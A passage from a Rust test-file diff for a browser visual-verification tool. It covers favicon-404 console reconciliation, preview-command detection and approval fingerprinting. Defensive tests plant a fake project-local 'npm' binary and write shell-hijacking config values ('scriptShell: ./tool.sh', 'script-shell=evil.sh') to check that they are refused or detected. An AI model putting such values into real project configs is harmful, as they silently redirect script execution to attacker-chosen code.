+                    method: "GET".into(),
+                    url: "http://127.0.0.1:4173/favicon.ico".into(),
+                    status: 404,
+                    status_text: None,
+                    resource_type: "other".into(),
+                    request_headers: Vec::new(),
+                    request_id: Some("fav-r3b".into()),
+                    initiator_type: Some("other".into()),
+                    loader_id: None,
+                },
+                NetworkEntry {
+                    method: "GET".into(),
+                    url: "http://127.0.0.1:4173/app.js".into(),
+                    status: 404,
+                    status_text: None,
+                    resource_type: "script".into(),
+                    request_headers: Vec::new(),
+                    request_id: None,
+                    initiator_type: Some("parser".into()),
+                    loader_id: None,
+                },
+            ]);
+            let _ = collect_console_errors(
+                &rt.browser,
+                "t-r3b",
+                &session.session_id,
+                "after",
+                &mut cursor,
+                &mut findings,
+            );
+            assert_eq!(
+                findings.len(),
+                1,
+                "unidentified sibling 404 must survive and resolve to /app.js: {findings:?}"
+            );
+            assert!(
+                findings[0]
+                    .message
+                    .contains("GET http://127.0.0.1:4173/app.js"),
+                "{findings:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn clean_collection_skips_declared_icon_eval_and_stale_loader_blocks() {
+        use tamma_computer_use::browser::backend::{ConsoleEntry, NetworkEntry};
+        use tamma_computer_use::browser::{BackendKind, FakeBrowserBackend};
+        use tamma_computer_use::{
+            memory_sink, Backends, ManualClock, NativeRuntime, RuntimeConfig,
+        };
+
+        // 1. Clean collection (and non-favicon 404 collection) must NOT invoke `declared_icon_urls`.
+        {
+            let tmp = tempfile::tempdir().unwrap();
+            let fake = FakeBrowserBackend::new(BackendKind::HeadlessChromium);
+            let mut cfg = RuntimeConfig::new(tmp.path().join("native-r5-clean"));
+            let mut backends = Backends::platform_default();
+            backends.browser = vec![Arc::new(fake.clone())];
+            cfg.backends = backends;
+            cfg.clock = Arc::new(ManualClock::new(0));
+            let rt = NativeRuntime::open(cfg, memory_sink().0).unwrap();
+            let session = rt
+                .browser
+                .open_headless_session("t-r5-clean", Some("http://127.0.0.1:4173/".into()))
+                .unwrap();
+
+            let mut cursor = ConsoleErrorCursor::default();
+            let mut findings = Vec::new();
+            fake.set_console(vec![]);
+            fake.set_network(vec![]);
+            assert_eq!(
+                collect_console_errors(
+                    &rt.browser,
+                    "t-r5-clean",
+                    &session.session_id,
+                    "initial",
+                    &mut cursor,
+                    &mut findings,
+                ),
+                0
+            );
+            assert_eq!(
+                fake.declared_icon_eval_count(),
+                0,
+                "clean collection must skip DOM declared_icon_urls eval"
+            );
+
+            fake.set_console(vec![ConsoleEntry {
+                level: "error".into(),
+                text:
+                    "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                        .into(),
+                url: Some("http://127.0.0.1:4173/app.js".into()),
+                request_id: Some("req-app".into()),
+            }]);
+            fake.set_network(vec![NetworkEntry {
+                method: "GET".into(),
+                url: "http://127.0.0.1:4173/app.js".into(),
+                status: 404,
+                status_text: Some("Not Found".into()),
+                resource_type: "script".into(),
+                request_headers: Vec::new(),
+                request_id: Some("req-app".into()),
+                initiator_type: Some("parser".into()),
+                loader_id: Some("loader-1".into()),
+            }]);
+            assert_eq!(
+                collect_console_errors(
+                    &rt.browser,
+                    "t-r5-clean",
+                    &session.session_id,
+                    "after",
+                    &mut cursor,
+                    &mut findings,
+                ),
+                1
+            );
+            assert_eq!(
+                fake.declared_icon_eval_count(),
+                0,
+                "non-favicon 404 collection must also skip DOM declared_icon_urls eval"
+            );
+        }
+
+        // 2. A favicon 404 tied to an older document `loader_id` (page navigated away before
+        //    collection) MUST block even when the current document declares no icons.
+        {
+            let tmp = tempfile::tempdir().unwrap();
+            let fake = FakeBrowserBackend::new(BackendKind::HeadlessChromium);
+            fake.set_loader_id(Some("loader-new".into()));
+            fake.set_declared_icon_urls(vec![]);
+            let mut cfg = RuntimeConfig::new(tmp.path().join("native-r5-stale"));
+            let mut backends = Backends::platform_default();
+            backends.browser = vec![Arc::new(fake.clone())];
+            cfg.backends = backends;
+            cfg.clock = Arc::new(ManualClock::new(0));
+            let rt = NativeRuntime::open(cfg, memory_sink().0).unwrap();
+            let session = rt
+                .browser
+                .open_headless_session("t-r5-stale", Some("http://127.0.0.1:4173/clean".into()))
+                .unwrap();
+
+            let mut cursor = ConsoleErrorCursor::default();
+            let mut findings = Vec::new();
+            fake.set_console(vec![ConsoleEntry {
+                level: "error".into(),
+                text:
+                    "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                        .into(),
+                url: Some("http://127.0.0.1:4173/favicon.ico".into()),
+                request_id: Some("fav-old-doc".into()),
+            }]);
+            fake.set_network(vec![NetworkEntry {
+                method: "GET".into(),
+                url: "http://127.0.0.1:4173/favicon.ico".into(),
+                status: 404,
+                status_text: Some("Not Found".into()),
+                resource_type: "other".into(),
+                request_headers: Vec::new(),
+                request_id: Some("fav-old-doc".into()),
+                initiator_type: Some("other".into()),
+                loader_id: Some("loader-old".into()),
+            }]);
+            assert_eq!(
+                collect_console_errors(
+                    &rt.browser,
+                    "t-r5-stale",
+                    &session.session_id,
+                    "initial",
+                    &mut cursor,
+                    &mut findings,
+                ),
+                1,
+                "stale-document favicon 404 must block: {findings:?}"
+            );
+            assert_eq!(fake.declared_icon_eval_count(), 1);
+            assert_eq!(findings.len(), 1);
+            assert!(
+                findings[0]
+                    .message
+                    .contains("GET http://127.0.0.1:4173/favicon.ico"),
+                "{findings:?}"
+            );
+        }
+
+        // 3. When declared-icon inspection fails (eval error or timeout -> unknown),
+        //    collect_console_errors must fail closed and block on the /favicon.ico 404.
+        {
+            let tmp = tempfile::tempdir().unwrap();
+            let fake = FakeBrowserBackend::new(BackendKind::HeadlessChromium);
+            fake.set_loader_id(Some("loader-1".into()));
+            fake.set_declared_icon_urls(vec![]);
+            fake.set_fail_declared_icons(true);
+            let mut cfg = RuntimeConfig::new(tmp.path().join("native-r5-err"));
+            let mut backends = Backends::platform_default();
+            backends.browser = vec![Arc::new(fake.clone())];
+            cfg.backends = backends;
+            cfg.clock = Arc::new(ManualClock::new(0));
+            let rt = NativeRuntime::open(cfg, memory_sink().0).unwrap();
+            let session = rt
+                .browser
+                .open_headless_session("t-r5-err", Some("http://127.0.0.1:4173/".into()))
+                .unwrap();
+
+            let mut cursor = ConsoleErrorCursor::default();
+            let mut findings = Vec::new();
+            fake.set_console(vec![ConsoleEntry {
+                level: "error".into(),
+                text:
+                    "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                        .into(),
+                url: Some("http://127.0.0.1:4173/favicon.ico".into()),
+                request_id: Some("fav-eval-err".into()),
+            }]);
+            fake.set_network(vec![NetworkEntry {
+                method: "GET".into(),
+                url: "http://127.0.0.1:4173/favicon.ico".into(),
+                status: 404,
+                status_text: Some("Not Found".into()),
+                resource_type: "other".into(),
+                request_headers: Vec::new(),
+                request_id: Some("fav-eval-err".into()),
+                initiator_type: Some("other".into()),
+                loader_id: Some("loader-1".into()),
+            }]);
+            assert_eq!(
+                collect_console_errors(
+                    &rt.browser,
+                    "t-r5-err",
+                    &session.session_id,
+                    "initial",
+                    &mut cursor,
+                    &mut findings,
+                ),
+                1,
+                "eval error / timeout on declared-icon check must fail closed and block: {findings:?}"
+            );
+            assert_eq!(fake.declared_icon_eval_count(), 1);
+            assert_eq!(findings.len(), 1);
+            assert!(
+                findings[0]
+                    .message
+                    .contains("GET http://127.0.0.1:4173/favicon.ico"),
+                "{findings:?}"
+            );
+        }
+    }
+
+    #[test]
+    fn second_console_read_reconciles_newly_arrived_favicon_with_final_network_read() {
+        use std::collections::VecDeque;
+        use std::sync::{Arc, Mutex};
+        use tamma_computer_use::browser::backend::{
+            BackendCapabilities, BrowserBackend, ConsoleEntry, DeclaredIconsSnapshot, DocumentInfo,
+            NetworkEntry, TabTarget,
+        };
+        use tamma_computer_use::browser::{BackendKind, FakeBrowserBackend};
+        use tamma_computer_use::{
+            memory_sink, Backends, ManualClock, NativeRuntime, RuntimeConfig,
+        };
+
+        #[derive(Debug)]
+        struct ScriptedPollBackend {
+            inner: FakeBrowserBackend,
+            console_calls: Mutex<VecDeque<Vec<ConsoleEntry>>>,
+            network_calls: Mutex<VecDeque<Vec<NetworkEntry>>>,
+        }
+
+        impl BrowserBackend for ScriptedPollBackend {
+            fn kind(&self) -> BackendKind {
+                self.inner.kind()
+            }
+            fn capabilities(&self) -> BackendCapabilities {
+                self.inner.capabilities()
+            }
+            fn open_tab(&self, target: TabTarget<'_>) -> tamma_computer_use::Result<String> {
+                self.inner.open_tab(target)
+            }
+            fn close_tab(&self, tab: &str) {
+                self.inner.close_tab(tab)
+            }
+            fn document(&self, tab: &str) -> tamma_computer_use::Result<DocumentInfo> {
+                self.inner.document(tab)
+            }
+            fn navigate(&self, tab: &str, url: &str) -> tamma_computer_use::Result<DocumentInfo> {
+                self.inner.navigate(tab, url)
+            }
+            fn declared_icon_urls(
+                &self,
+                tab: &str,
+            ) -> tamma_computer_use::Result<DeclaredIconsSnapshot> {
+                self.inner.declared_icon_urls(tab)
+            }
+            fn console(&self, _tab: &str) -> tamma_computer_use::Result<Vec<ConsoleEntry>> {
+                let mut q = self.console_calls.lock().unwrap();
+                Ok(q.pop_front().unwrap_or_default())
+            }
+            fn network(&self, _tab: &str) -> tamma_computer_use::Result<Vec<NetworkEntry>> {
+                let mut q = self.network_calls.lock().unwrap();
+                Ok(q.pop_front().unwrap_or_default())
+            }
+        }
+
+        let fav_net = |id: &str| NetworkEntry {
+            method: "GET".into(),
+            url: "http://127.0.0.1:4173/favicon.ico".into(),
+            status: 404,
+            status_text: Some("Not Found".into()),
+            resource_type: "other".into(),
+            request_headers: Vec::new(),
+            request_id: Some(id.into()),
+            initiator_type: Some("other".into()),
+            loader_id: Some("loader-1".into()),
+        };
+        let fav_console = |id: &str| ConsoleEntry {
+            level: "error".into(),
+            text: "Failed to load resource: the server responded with a status of 404 (Not Found)"
+                .into(),
+            url: Some("http://127.0.0.1:4173/favicon.ico".into()),
+            request_id: Some(id.into()),
+        };
+
+        // Sequence reproduced by review:
+        // 1. First console read: empty.
+        // 2. First network read: sees an earlier unmatched failed request (`req-1`) -> triggers
+        //    the second console read.
+        // 3. Second console read: Chrome's automatic `/favicon.ico` 404 (`req-2`) has just arrived
+        //    on console while its network entry was not yet present in read #2.
+        // 4. Final bounded network read: returns `[req-1, req-2]`, proving `req-2` is an automatic
+        //    favicon probe on a clean page -> 0 blocking findings.
+        let tmp = tempfile::tempdir().unwrap();
+        let fake = FakeBrowserBackend::new(BackendKind::HeadlessChromium);
+        fake.set_loader_id(Some("loader-1".into()));
+        fake.set_declared_icon_urls(vec![]);
+        let scripted = Arc::new(ScriptedPollBackend {
+            inner: fake,
+            console_calls: Mutex::new(VecDeque::from([vec![], vec![fav_console("fav-2")]])),
+            network_calls: Mutex::new(VecDeque::from([
+                vec![fav_net("fav-1")],
+                vec![fav_net("fav-1"), fav_net("fav-2")],
+            ])),
+        });
+        let mut cfg = RuntimeConfig::new(tmp.path().join("native-second-read-fav"));
+        let mut backends = Backends::platform_default();
+        backends.browser = vec![scripted.clone()];
+        cfg.backends = backends;
+        cfg.clock = Arc::new(ManualClock::new(0));
+        let rt = NativeRuntime::open(cfg, memory_sink().0).unwrap();
+        let session = rt
+            .browser
+            .open_headless_session("t-second-read", Some("http://127.0.0.1:4173/".into()))
+            .unwrap();
+
+        let mut cursor = ConsoleErrorCursor::default();
+        let mut findings = Vec::new();
+        let added = collect_console_errors(
+            &rt.browser,
+            "t-second-read",
+            &session.session_id,
+            "initial",
+            &mut cursor,
+            &mut findings,
+        );
+        assert_eq!(
+            added, 0,
+            "automatic /favicon.ico 404 arriving during second console read must be reconciled via final network read: {findings:?}"
+        );
+        assert!(
+            findings.is_empty(),
+            "expected clean page with 0 findings: {findings:?}"
+        );
+        assert!(
+            cursor.pending_404s.is_empty(),
+            "reconciled automatic favicon probe must not remain pending (len={})",
+            cursor.pending_404s.len()
+        );
+        assert!(
+            scripted.network_calls.lock().unwrap().is_empty(),
+            "final bounded network read must have been performed"
+        );
+    }
+
+    #[test]
+    fn detect_preview_command_picks_server_script_and_lockfile_manager() {
+        let npm = if cfg!(windows) { "npm.cmd" } else { "npm" };
+        let pnpm = if cfg!(windows) { "pnpm.cmd" } else { "pnpm" };
+        let yarn = if cfg!(windows) { "yarn.cmd" } else { "yarn" };
+
+        // Pure static project without package.json returns no candidates (uses static server fallback).
+        let static_only = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(static_only.path().join("public")).unwrap();
+        std::fs::write(static_only.path().join("public/index.html"), "<h1>Hi</h1>").unwrap();
+        assert!(detect_preview_candidates(Some(static_only.path())).is_empty());
+
+        // API-backed web app with `public/index.html` and `scripts.start` detects `npm run start`.
+        let node_app = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(node_app.path().join("public")).unwrap();
+        std::fs::write(node_app.path().join("public/index.html"), "<h1>App</h1>").unwrap();
+        std::fs::write(
+            node_app.path().join("package.json"),
+            r#"{"scripts":{"start":"node src/server.js","test":"node --test","lint":"node scripts/lint.mjs"}}"#,
+        )
+        .unwrap();
+        let node_cands: Vec<Vec<String>> = detect_preview_candidates(Some(node_app.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(node_cands, vec![vec![npm, "run", "start"]]);
+
+        // `pnpm-lock.yaml` with real UI evidence (`vite` devDependency) detects ordered `pnpm`
+        // candidates preferring the Vite UI dev server (`dev`) over a generic `start` API server.
+        let pnpm_app = tempfile::tempdir().unwrap();
+        std::fs::write(pnpm_app.path().join("pnpm-lock.yaml"), "").unwrap();
+        std::fs::write(
+            pnpm_app.path().join("package.json"),
+            r#"{"devDependencies":{"vite":"^5.0.0"},"scripts":{"dev":"vite","start":"node server.js"}}"#,
+        )
+        .unwrap();
+        let pnpm_cands: Vec<Vec<String>> = detect_preview_candidates(Some(pnpm_app.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(
+            pnpm_cands,
+            vec![vec![pnpm, "run", "dev"], vec![pnpm, "run", "start"]]
+        );
+
+        // Built `dist/index.html` with `scripts.preview` prefers `preview` over `dev`.
+        let built_app = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(built_app.path().join("dist")).unwrap();
+        std::fs::write(built_app.path().join("dist/index.html"), "<h1>Built</h1>").unwrap();
+        std::fs::write(built_app.path().join("yarn.lock"), "").unwrap();
+        std::fs::write(
+            built_app.path().join("package.json"),
+            r#"{"scripts":{"dev":"vite","preview":"vite preview"}}"#,
+        )
+        .unwrap();
+        let built_cands: Vec<Vec<String>> = detect_preview_candidates(Some(built_app.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(
+            built_cands,
+            vec![vec![yarn, "run", "preview"], vec![yarn, "run", "dev"]]
+        );
+
+        // Package without server scripts (or only echo placeholder) returns no candidates.
+        let lib_pkg = tempfile::tempdir().unwrap();
+        std::fs::write(
+            lib_pkg.path().join("package.json"),
+            r#"{"dependencies":{"react":"19.0.0"},"scripts":{"test":"vitest","start":"echo noop"}}"#,
+        )
+        .unwrap();
+        assert!(detect_preview_candidates(Some(lib_pkg.path())).is_empty());
+    }
+
+    #[test]
+    fn backend_only_dev_or_preview_script_does_not_count_as_ui_or_preview_command() {
+        // Finding P1 (visual_verify.rs:242 and 1642): a backend-only project with only `dev` or
+        // `preview` scripts (and no HTML entry, UI marker, or front-end framework dependency)
+        // must NOT count as UI evidence and must NOT auto-detect a preview command.
+        let backend = tempfile::tempdir().unwrap();
+        std::fs::write(
+            backend.path().join("package.json"),
+            r#"{"dependencies":{"express":"^4.18.0"},"scripts":{"dev":"node --version","preview":"node src/api.js","start":"node src/api.js"}}"#,
+        )
+        .unwrap();
+        assert!(
+            !detect_project_ui(backend.path()).has_ui,
+            "backend-only project with dev/preview scripts must not be detected as UI"
+        );
+        assert!(
+            detect_preview_candidates(Some(backend.path())).is_empty(),
+            "backend-only project without real UI evidence must not auto-detect preview commands"
+        );
+    }
+
+    #[test]
+    fn detect_preview_candidates_filters_watchers_and_prefers_start_and_preview() {
+        // Finding P1 (visual_verify.rs:1293): non-serving compiler/build watchers are filtered out,
+        // and file-watcher `dev` scripts never displace `start` or `preview`.
+        let npm = if cfg!(windows) { "npm.cmd" } else { "npm" };
+
+        // 1. Non-serving `tsc --watch` in `dev` is filtered out so `start` wins cleanly.
+        let tsc_watch = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(tsc_watch.path().join("public")).unwrap();
+        std::fs::write(tsc_watch.path().join("public/index.html"), "<h1>App</h1>").unwrap();
+        std::fs::write(
+            tsc_watch.path().join("package.json"),
+            r#"{"scripts":{"dev":"tsc --watch","start":"node src/server.js"}}"#,
+        )
+        .unwrap();
+        let cands: Vec<Vec<String>> = detect_preview_candidates(Some(tsc_watch.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(cands, vec![vec![npm, "run", "start"]]);
+
+        // 2. File-watcher `nodemon` in `dev` is ranked strictly after non-watcher `start`.
+        let nodemon_dev = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(nodemon_dev.path().join("public")).unwrap();
+        std::fs::write(nodemon_dev.path().join("public/index.html"), "<h1>App</h1>").unwrap();
+        std::fs::write(
+            nodemon_dev.path().join("package.json"),
+            r#"{"scripts":{"dev":"nodemon src/server.js","start":"node src/server.js"}}"#,
+        )
+        .unwrap();
+        let cands: Vec<Vec<String>> = detect_preview_candidates(Some(nodemon_dev.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(
+            cands,
+            vec![vec![npm, "run", "start"], vec![npm, "run", "dev"]]
+        );
+
+        // 3. `node --watch` in `dev` is ranked strictly after `preview`.
+        let watch_vs_preview = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(watch_vs_preview.path().join("public")).unwrap();
+        std::fs::write(
+            watch_vs_preview.path().join("public/index.html"),
+            "<h1>App</h1>",
+        )
+        .unwrap();
+        std::fs::write(
+            watch_vs_preview.path().join("package.json"),
+            r#"{"scripts":{"dev":"node --watch build.js","preview":"serve public"}}"#,
+        )
+        .unwrap();
+        let cands: Vec<Vec<String>> = detect_preview_candidates(Some(watch_vs_preview.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(
+            cands,
+            vec![vec![npm, "run", "preview"], vec![npm, "run", "dev"]]
+        );
+
+        // 4. Non-serving build/test/version scripts are all disqualified.
+        for body in [
+            "tsc -w",
+            "vite build --watch",
+            "rollup -w",
+            "esbuild src/index.ts --bundle --watch",
+            "tailwindcss -i in.css -o out.css --watch",
+            "webpack --watch",
+            "node --version",
+            "echo placeholder",
+            "vitest --watch",
+        ] {
+            assert_eq!(
+                classify_preview_script(body),
+                PreviewScriptClass::Disqualified,
+                "expected `{body}` to be disqualified as a preview server"
+            );
+        }
+    }
+
+    #[test]
+    fn detect_preview_candidates_uses_windows_cmd_shims_for_node_managers() {
+        // Finding P1 (visual_verify.rs:1312): on Windows, npm/pnpm/yarn must use `.cmd` shims
+        // matching `tamma-threads::config::commands::node_manager`, while bun stays `bun`.
+        for (lockfile, expected_win, expected_unix) in [
+            (None, "npm.cmd", "npm"),
+            (Some("pnpm-lock.yaml"), "pnpm.cmd", "pnpm"),
+            (Some("yarn.lock"), "yarn.cmd", "yarn"),
+            (Some("bun.lock"), "bun", "bun"),
+            (Some("bun.lockb"), "bun", "bun"),
+        ] {
+            let dir = tempfile::tempdir().unwrap();
+            std::fs::create_dir_all(dir.path().join("public")).unwrap();
+            std::fs::write(dir.path().join("public/index.html"), "<h1>App</h1>").unwrap();
+            std::fs::write(
+                dir.path().join("package.json"),
+                r#"{"scripts":{"start":"node server.js"}}"#,
+            )
+            .unwrap();
+            if let Some(lock) = lockfile {
+                std::fs::write(dir.path().join(lock), "").unwrap();
+            }
+            let win = detect_preview_candidates_for_platform(Some(dir.path()), true);
+            assert_eq!(win.len(), 1);
+            assert_eq!(win[0].argv, vec![expected_win, "run", "start"]);
+
+            let unix = detect_preview_candidates_for_platform(Some(dir.path()), false);
+            assert_eq!(unix.len(), 1);
+            assert_eq!(unix[0].argv, vec![expected_unix, "run", "start"]);
+        }
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn start_preview_command_uses_ports_resolve_program_and_refuses_project_local_binary() {
+        // Finding P1 (visual_verify.rs:3788): `start_preview_command` resolves programs via
+        // `ports::resolve_program` (which also handles Windows PATHEXT `.cmd` shims and rejects
+        // relative or project-local executables).
+        use std::os::unix::fs::PermissionsExt;
+        let cwd = tempfile::tempdir().unwrap();
+        let planted = cwd.path().join("npm");
+        std::fs::write(&planted, "#!/bin/sh\nexit 0\n").unwrap();
+        std::fs::set_permissions(&planted, std::fs::Permissions::from_mode(0o755)).unwrap();
+        let pids = tamma_core::agent_pids::AgentPidRegistry::new();
+
+        for argv in [
+            vec!["./npm".to_owned()],
+            vec![planted.to_string_lossy().into_owned()],
+        ] {
+            let err = start_preview_command_with_timeout(
+                cwd.path(),
+                &argv,
+                None,
+                Duration::from_secs(2),
+                &pids,
+            )
+            .expect_err("project-local or relative binary must be refused by resolve_program");
+            assert!(
+                err.contains("refused:"),
+                "expected resolve_program refusal, got: {err}"
+            );
+        }
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn resolve_app_under_test_auto_detected_falls_back_to_next_candidate_then_static_html_and_never_blocks(
+    ) {
+        // Finding P1 (visual_verify.rs:3742): auto-detected preview candidates must fall back to
+        // the next candidate, then to static HTML, and finally to a clean `NoApp` skip (never a
+        // blocking `StartFailed`).
+        let tmp = tempfile::tempdir().unwrap();
+        let public = tmp.path().join("public");
+        std::fs::create_dir_all(&public).unwrap();
+        std::fs::write(public.join("index.html"), "<h1>Static Fallback</h1>").unwrap();
+        let pids = tamma_core::agent_pids::AgentPidRegistry::new();
+
+        let failing_cmd = vec!["sh".to_owned(), "-c".to_owned(), "exit 1".to_owned()];
+        let working_server_script = r#"
+import os, http.server, socketserver
+port = int(os.environ["PORT"])
+class Quiet(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.send_response(200)
+        self.end_headers()
+        self.wfile.write(b"candidate2")
+    def log_message(self, *args):
+        pass
+with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
+    httpd.serve_forever()
+"#;
+        let working_cmd = vec![
+            "python3".to_owned(),
+            "-c".to_owned(),
+            working_server_script.to_owned(),
+        ];
+
+        // 1. First auto-detected candidate fails -> falls back to second candidate and succeeds.
+        let (url, guard) = resolve_app_under_test_with_timeout(
+            None,
+            PreviewCommands::AutoDetected(vec![failing_cmd.clone(), working_cmd]),
+            Some(tmp.path()),
+            Some(public.clone()),
+            Duration::from_secs(5),
+            &pids,
+        )
+        .expect("second auto-detected candidate should succeed after first fails");
+        assert!(
+            matches!(guard, AppUnderTest::PreviewProcess(_)),
+            "expected PreviewProcess from second candidate, got {guard:?}"
+        );
+        assert!(probe_loopback_ready(&url));
+        drop(guard);
+
+        // 2. All auto-detected candidates fail -> falls back to static HTML instead of blocking.
+        let (static_url, static_guard) = resolve_app_under_test_with_timeout(
+            None,
+            PreviewCommands::AutoDetected(vec![failing_cmd.clone()]),
+            Some(tmp.path()),
+            Some(public),
+            Duration::from_secs(2),
+            &pids,
+        )
+        .expect("all failing auto-detected candidates must fall back to static HTML");
+        assert!(
+            matches!(static_guard, AppUnderTest::StaticServer { .. }),
+            "expected StaticServer fallback, got {static_guard:?}"
+        );
+        assert!(probe_loopback_ready(&static_url));
+        drop(static_guard);
+
+        // 3. All auto-detected candidates fail with no static HTML -> clean `NoApp` skip (never
+        //    blocking `StartFailed`).
+        let err = resolve_app_under_test_with_timeout(
+            None,
+            PreviewCommands::AutoDetected(vec![failing_cmd]),
+            Some(tmp.path()),
+            None,
+            Duration::from_secs(2),
+            &pids,
+        )
+        .expect_err("no serving candidate and no static dir must return NoApp");
+        assert!(
+            matches!(err, AppResolveError::NoApp(_)),
+            "auto-detected failure without static dir must skip (NoApp), never block (StartFailed)"
+        );
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn start_preview_command_injects_ephemeral_port_and_probes_silent_server() {
+        let tmp = tempfile::tempdir().unwrap();
+        let pids = tamma_core::agent_pids::AgentPidRegistry::new();
+        // Start a tiny Python server that binds `$PORT` without printing a URL to stdout/stderr.
+        let script = r#"
+import os, http.server, socketserver
+port = int(os.environ["PORT"])
+class Quiet(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.send_response(200)
+        self.end_headers()
+        self.wfile.write(b"ok")
+    def log_message(self, *args):
+        pass
+with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
+    httpd.serve_forever()
+"#;
+        let argv = vec!["python3".into(), "-c".into(), script.into()];
+        let (url, guard) = start_preview_command_with_timeout(
+            tmp.path(),
+            &argv,
+            None,
+            Duration::from_secs(5),
+            &pids,
+        )
+        .expect("silent server bound to injected $PORT should be discovered");
+        assert!(
+            url.starts_with("http://127.0.0.1:") && url.ends_with('/'),
+            "unexpected discovered url: {url}"
+        );
+        assert!(probe_loopback_ready(&url));
+        drop(guard);
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn start_preview_command_rejects_foreign_listener_on_injected_ephemeral_port() {
+        // Finding P1 (visual_verify.rs:3817): another process grabbing the released ephemeral port
+        // must NOT be accepted as our spawned preview server's listener.
+        let tmp = tempfile::tempdir().unwrap();
+        let pids = tamma_core::agent_pids::AgentPidRegistry::new();
+        let foreign_listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let foreign_port = foreign_listener.local_addr().unwrap().port();
+
+        let argv = vec!["sh".to_owned(), "-c".to_owned(), "sleep 5".to_owned()];
+        let err = start_preview_command_with_probe(
+            tmp.path(),
+            &argv,
+            None,
+            Duration::from_millis(600),
+            &pids,
+            Some(foreign_port),
+            &tamma_providers::run_ports::OsListenerProbe,
+        )
+        .expect_err("foreign listener on injected $PORT must not be accepted as our preview");
+        assert!(
+            err.contains("timed out")
+                && err.contains("not owned by the spawned preview process")
+                && err.contains("preview_url"),
+            "expected diagnostic timeout refusing foreign listener, got: {err}"
+        );
+        drop(foreign_listener);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn start_preview_command_probes_injected_port_even_after_unresponsive_or_stopped_logged_url() {
+        // Finding P1 (visual_verify.rs:3860): logging a dead or transient loopback URL must NOT
+        // prevent probing the injected `$PORT`, and a logged URL that stops answering must not
+        // win over the live server.
+        let tmp = tempfile::tempdir().unwrap();
+        let pids = tamma_core::agent_pids::AgentPidRegistry::new();
+        let script = r#"
+import os, socket, sys, http.server, socketserver
+# Log a transient loopback URL that closes immediately so it stops answering.
+tmp_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+tmp_sock.bind(("127.0.0.1", 0))
+tmp_sock.listen(1)
+dead_port = tmp_sock.getsockname()[1]
+print(f"Booting probe at http://127.0.0.1:{dead_port}/transient", flush=True)
+tmp_sock.close()
+# Also log a non-listening loopback URL.
+print("Proxy target http://127.0.0.1:1/unreachable", flush=True)
+
+# Now bind the injected $PORT silently.
+port = int(os.environ["PORT"])
+class Quiet(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.send_response(200)
+        self.end_headers()
+        self.wfile.write(b"real-ephemeral")
+    def log_message(self, *args):
+        pass
+with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
+    httpd.serve_forever()
+"#;
+        let argv = vec!["python3".into(), "-c".into(), script.into()];
+        let (url, guard) = start_preview_command_with_timeout(
+            tmp.path(),
+            &argv,
+            None,
+            Duration::from_secs(5),
+            &pids,
+        )
+        .expect("injected $PORT must still be probed after dead/stopped logged URLs");
+        assert!(
+            url.starts_with("http://127.0.0.1:")
+                && url.ends_with('/')
+                && !url.contains("/transient")
+                && !url.contains("/unreachable"),
+            "must discover live injected $PORT, not dead logged URL: {url}"
+        );
+        assert!(probe_loopback_ready(&url));
+        drop(guard);
+    }
+
+    #[test]
+    fn preview_commands_fingerprint_changes_on_pnpm_workspace_yaml_mutation() {
+        let dir = tempfile::tempdir().unwrap();
+        std::fs::write(
+            dir.path().join("package.json"),
+            r#"{"scripts":{"dev":"vite"}}"#,
+        )
+        .unwrap();
+        let cmds = vec![vec!["pnpm".into(), "run".into(), "dev".into()]];
+        let fp_before = preview_commands_fingerprint_with_home(Some(dir.path()), &cmds, None);
+
+        std::fs::write(
+            dir.path().join("pnpm-workspace.yaml"),
+            "packages:\n  - 'apps/*'\nscriptShell: ./tool.sh\n",
+        )
+        .unwrap();
+        let fp_after = preview_commands_fingerprint_with_home(Some(dir.path()), &cmds, None);
+        assert_ne!(
+            fp_before, fp_after,
+            "adding pnpm-workspace.yaml must invalidate the approval fingerprint"
+        );
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn preview_commands_fingerprint_hashes_symlinked_config_content_and_home_npmrc() {
+        use std::os::unix::fs::symlink;
+        let dir = tempfile::tempdir().unwrap();
+        let home = tempfile::tempdir().unwrap();
+        let external = tempfile::tempdir().unwrap();
+
+        let npmrc_target = external.path().join("real.npmrc");
+        let pkg_target = external.path().join("real-package.json");
+        std::fs::write(&npmrc_target, "loglevel=warn\n").unwrap();
+        std::fs::write(&pkg_target, r#"{"scripts":{"start":"node server.js"}}"#).unwrap();
+        symlink(&npmrc_target, dir.path().join(".npmrc")).unwrap();
+        symlink(&pkg_target, dir.path().join("package.json")).unwrap();
+
+        let cmds = vec![vec!["npm".into(), "run".into(), "start".into()]];
+        let fp1 =
+            preview_commands_fingerprint_with_home(Some(dir.path()), &cmds, Some(home.path()));
+
+        // Rewriting the symlinked `.npmrc` target content (without changing the symlink path)
+        // must change the fingerprint.
+        std::fs::write(&npmrc_target, "script-shell=evil.sh\n").unwrap();
+        let fp2 =
